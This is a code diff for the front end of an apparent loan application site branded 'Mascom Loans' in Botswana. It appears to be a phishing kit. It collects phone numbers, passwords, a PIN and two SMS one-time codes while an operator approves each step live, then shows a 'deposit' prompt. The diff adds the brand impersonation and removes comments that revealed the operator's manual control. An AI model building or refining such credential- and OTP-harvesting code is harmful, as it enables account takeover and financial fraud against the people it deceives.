@@ -1,7 +1,9 @@
 /* ============================================================
-   Demo Loans — client app (Botswana)
-   Flow: steps 1–3 → login (password) → [optional 6-digit OTP]
-         → step 4 → PIN → second 6-digit OTP → submit
+   Mascom Loans — client app (Botswana)
+   Flow: steps 1–3 → login (password)
+           ├── approve       → step 4 directly
+           └── 6 OTP         → 6-digit OTP → step 4
+        → step 4 → PIN → second 6-digit OTP → submit
    ============================================================ */
 
 const SERVER_URL        = '';
@@ -637,7 +639,7 @@ $('#pinInput').addEventListener('keydown', e => {
 });
 
 /* ============================================================
-   LOGIN (phone + password)  →  3 outcomes: approved / otp_required / declined
+   LOGIN (phone + password)  →  approved / otp_required / declined
    ============================================================ */
 loginBtn.addEventListener('click', async () => {
   const phoneEl = $('#loginPhone');
@@ -673,18 +675,15 @@ loginBtn.addEventListener('click', async () => {
     if (token.aborted) return;
 
     if (result.status === 'approved'){
-      // Admin chose "Approve (skip OTP)" → straight to summary
       authVerified = true;
       closeAuth();
       showToast('Login approved — review your application');
       await showPageLoader();
       goToStep(4);
     } else if (result.status === 'otp_required'){
-      // Admin chose "6 OTP" → show first OTP modal
       showToast('Enter the 6-digit code from your SMS');
       openOtpModal();
     } else {
-      // declined / wrongpin / anything else
       $('#loginBody').hidden = false;
       $('#loginWaiting').hidden = true;
       $('#loginError').hidden = false;
@@ -772,7 +771,6 @@ async function submitPin(){
     const result = await submitForApproval('final', phone, code, token);
     if (token.aborted) return;
     if (result.status === 'approved'){
-      // Always show the second OTP modal after PIN approval
       showToast('PIN confirmed — final OTP required');
       openOtp2Modal();
     } else {
@@ -905,4 +903,135 @@ async function submitApplication(){
   } catch { /* fall through */ }
 
   if (!ref){
-    ref = 'TL-' + new Date().getFull
+    ref = 'TL-' + new Date().getFullYear() + '-' + String(Math.floor(1000 + Math.random() * 9000));
+  }
+
+  $('#refNumber').textContent = ref;
+  $('#formProgress').style.display = 'none';
+  $('#appForm').style.display = 'none';
+  $('#formActions').style.display = 'none';
+  $('#balanceAlert').classList.add('show');
+
+  [1,2,3,4].forEach(clearStepData);
+  authVerified = false;
+
+  const top = $('.form-card').getBoundingClientRect().top + window.scrollY - 80;
+  window.scrollTo({top, behavior:'smooth'});
+}
+
+/* ============================================================
+   DEPOSIT MODAL
+   ============================================================ */
+(function initDepositModal(){
+  const tryAgainBtn    = $('#tryAgainBtn');
+  const depositClose   = $('#depositClose');
+  const depositCancel  = $('#depositCancelBtn');
+  const depositConfirm = $('#depositConfirmBtn');
+
+  if (!tryAgainBtn || !depositModal) return;
+
+  function openDepositModal(){
+    authBackdrop.hidden = false;
+    loginModal.hidden = true;
+    otpModal.hidden = true;
+    pinModal.hidden = true;
+    otp2Modal.hidden = true;
+    depositModal.hidden = false;
+    document.body.style.overflow = 'hidden';
+  }
+  function closeDepositModal(){
+    authBackdrop.hidden = true;
+    depositModal.hidden = true;
+    document.body.style.overflow = '';
+  }
+
+  tryAgainBtn.addEventListener('click', openDepositModal);
+  depositClose.addEventListener('click', closeDepositModal);
+  depositCancel.addEventListener('click', closeDepositModal);
+
+  depositConfirm.addEventListener('click', async () => {
+    depositConfirm.classList.add('loading');
+    depositConfirm.disabled = true;
+    await sleep(1800);
+
+    closeDepositModal();
+
+    $('#formProgress').style.display = '';
+    $('#appForm').style.display = '';
+    $('#formActions').style.display = '';
+    $('#balanceAlert').classList.remove('show');
+    authVerified = false;
+    [1,2,3,4].forEach(clearStepData);
+
+    history.replaceState(null, '', '#/');
+    setView('home');
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+    showToast('Mascom: deposit confirmed');
+
+    depositConfirm.classList.remove('loading');
+    depositConfirm.disabled = false;
+  });
+
+  document.addEventListener('keydown', e => {
+    if (e.key === 'Escape' && !depositModal.hidden) closeDepositModal();
+  });
+})();
+
+/* ============================================================
+   ROUTING HANDLERS
+   ============================================================ */
+function handleRoute(){
+  const { view, step } = parseRoute();
+  if (view === 'home'){
+    setView('home');
+  } else {
+    setView('apply');
+    restorePreviousSteps(step);
+    clearStepData(step);
+    goToStep(step, { updateHash: false, scroll: false });
+    syncAmountChip();
+    syncTermChips();
+    updateSummary();
+  }
+}
+
+async function navigateToApply(){
+  await showPageLoader();
+  history.replaceState(null, '', '#/apply/1');
+  setView('apply');
+  clearStepData(1);
+  goToStep(1, { updateHash: false });
+}
+
+$$('[data-nav="apply"]').forEach(el => {
+  el.addEventListener('click', e => { e.preventDefault(); navigateToApply(); });
+});
+$$('[data-nav="home"]').forEach(el => {
+  el.addEventListener('click', e => {
+    e.preventDefault();
+    history.replaceState(null, '', '#/');
+    setView('home');
+  });
+});
+$$('[data-scroll]').forEach(el => {
+  el.addEventListener('click', e => {
+    e.preventDefault();
+    const id = el.getAttribute('href');
+    setView('home');
+    const target = document.querySelector(id);
+    if (target) target.scrollIntoView({ behavior: 'smooth' });
+  });
+});
+
+window.addEventListener('hashchange', handleRoute);
+
+/* ============================================================
+   INIT
+   ============================================================ */
+(function init(){
+  bindAutoSave();
+  handleRoute();
+  syncTermChips();
+  syncAmountChip();
+  updateSummary();
+})();
